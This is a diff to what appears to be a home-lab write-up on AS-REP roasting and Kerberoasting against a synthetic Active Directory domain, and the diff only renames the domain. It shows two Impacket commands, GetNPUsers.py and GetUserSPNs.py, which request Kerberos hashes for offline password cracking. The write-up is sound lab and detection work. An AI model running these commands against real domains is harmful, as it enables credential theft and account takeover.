@@ -14,7 +14,7 @@ The short version: both attacks fired the alerts I'd written for them, one of th
 two passwords cracked in under a second, and the one that didn't crack taught me
 more than the one that did.
 
-> Everything here is synthetic. The domain reads as `bluegillbass.lab`, the staged
+> Everything here is synthetic. The domain reads as `ad.bluegillbass.lab`, the staged
 > accounts are fake service accounts in a fictional law firm, and the lab lives in
 > its own isolated network zones. See the [README](../README.md) for the redaction
 > rules.
@@ -77,7 +77,7 @@ required. Take it home, crack it offline.
 I ran it from the attack box with no credentials at all:
 
 ```bash
-GetNPUsers.py bluegillbass.lab/ -dc-ip 10.10.60.10 -usersfile users.txt \
+GetNPUsers.py ad.bluegillbass.lab/ -dc-ip 10.10.60.10 -usersfile users.txt \
     -request -format hashcat -no-pass -outputfile asrep.hash
 ```
 
@@ -150,7 +150,7 @@ for the first time:
 With the right password it worked:
 
 ```bash
-GetUserSPNs.py "bluegillbass.lab/svc-scanrecords:<password>" -dc-ip 10.10.60.10 \
+GetUserSPNs.py "ad.bluegillbass.lab/svc-scanrecords:<password>" -dc-ip 10.10.60.10 \
     -request -outputfile krb.hash
 ```
 
